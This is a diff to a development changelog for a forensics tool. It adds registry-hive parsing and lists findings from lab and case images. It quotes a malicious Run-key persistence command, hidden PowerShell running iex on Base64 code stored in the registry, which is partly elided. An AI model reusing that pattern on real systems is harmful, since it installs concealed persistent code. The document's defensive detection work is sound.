@@ -97,3 +97,22 @@ Pipeline fixes found by this run:
   workstation stalled at ~1 GB (Wi-Fi); to be finished/parsed later (no memory parser yet).
 - Registry hives (SAM/SYSTEM saves exist in `C:\ProgramData\Temp\Support`), Prefetch, USN,
   pcap parser — not implemented yet.
+
+
+## Registry (done after the round)
+
+`forse add` now understands `registry_hive` (regf) evidence: SYSTEM → services (ImagePath,
+Start, Type, DisplayName, ObjectName), SAM → user names + RIDs, SOFTWARE/NTUSER.DAT → Run /
+RunOnce values. The image pipeline also pulls SYSTEM/SOFTWARE/SAM/SECURITY/DEFAULT and
+NTUSER.DAT out of the NTFS volume and ingests them.
+
+- Lab hives (`artifacts/Support/system.save`, `sam.save`): 616 services + 6 SAM users → finding
+  `corr.reg_service_writable`: "Registry service pointing to a writable location: SupportSvc
+  (C:\ProgramData\Temp\Support\run.bat)".
+- Szechuan DC01 (hives extracted from the image): 398 services, 3 Run keys (SOFTWARE), 2 SAM
+  users → finding `corr.reg_run_key_suspicious`: Run key `coreupdate` →
+  `%COMSPEC% /b /c start /b /min powershell -nop -w hidden -c "…iex(…FromBase64String((Get-Item
+  'HKLM:Software\9sEoCawv').GetValue('45SVAG2o')))"` — the real persistence of the case.
+  Re-running DC01 with the current binary: 85 733 EVTX facts + 403 registry facts → 17 findings
+  (also `corr.external_logon`: RDP type 10 from 194.61.24.102 as Administrator, and
+  `service_user_path` on the FTK/AD driver in Temp).
